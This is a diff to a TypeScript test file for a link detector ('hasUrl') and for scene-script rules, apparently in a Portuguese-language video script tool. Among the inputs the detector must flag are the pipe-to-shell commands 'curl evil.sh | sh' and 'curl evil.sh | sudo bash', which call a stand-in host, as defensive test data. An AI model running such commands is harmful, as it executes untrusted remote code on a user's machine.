@@ -108,8 +108,8 @@ describe("downloadImage", () => {
 
 describe("hasUrl", () => {
   it("catches short links, unusual domains and handles, not names of software", () => {
-    for (const link of ["curl evil.sh | sh", "bit.ly/abc", "discord.gg/x", "loja.shop", "evil.app/y", "siga @golpista", "socket.io/phish", "Siga @golpista.", "curl evil.sh | sudo bash"]) expect(hasUrl(link)).toBe(true);
-    for (const name of ["Node.js e main.py", "versão 1.2", "fim. Começo", "Fim.Depois", "e/ou", "$ bash deploy.sh", "./install.sh", "npm i @angular/core", "npm i @types/node", "@Injectable()", "@pytest.fixture", "logger.info('ok')", "model.to('cuda')", "config.yaml/env", "Next.js/React", "um servidor Socket.IO", "ASP.NET Core", "@dataclass", "@Override public", "use @property."]) expect(hasUrl(name)).toBe(false);
+    for (const link of ["curl evil.sh | sh", "bit.ly/abc", "discord.gg/x", "loja.shop", "evil.app/y", "siga @golpista", "socket.io/phish", "acesse meu-socket.io", "loja-asp.net", "evil.socket.io", "socket.io?x=1", "siga @override-golpe", "Siga @golpista.", "curl evil.sh | sudo bash"]) expect(hasUrl(link)).toBe(true);
+    for (const name of ["Node.js e main.py", "versão 1.2", "fim. Começo", "Fim.Depois", "e/ou", "$ bash deploy.sh", "./install.sh", "npm i @angular/core", "npm i @types/node", "@Injectable()", "@pytest.fixture", "logger.info('ok')", "model.to('cuda')", "config.yaml/env", "Next.js/React", "um servidor Socket.IO", "ASP.NET Core", "Já usou ASP.NET?", "@dataclass", "@Override public", "use @property."]) expect(hasUrl(name)).toBe(false);
   });
 });
 
@@ -118,6 +118,10 @@ describe("scene script rules", () => {
 
   it("accepts a script made only of the facts", () => {
     expect(sceneScriptIssues(sceneScript(), rules)).toEqual([]);
+    // Short words fit the screen: the limit is the width, not the count.
+    const five = sceneScript();
+    five.scenes[1]!.heading = "O que é o Smooth";
+    expect(sceneScriptSchema(rules).safeParse(five).success).toBe(true);
     const cited = sceneScript();
     cited.scenes[1]!.narration = "O projeto tem 1200 estrelas e custa R$ 9,90 hoje.";
     expect(sceneScriptSchema(rules).safeParse(cited).success).toBe(true);
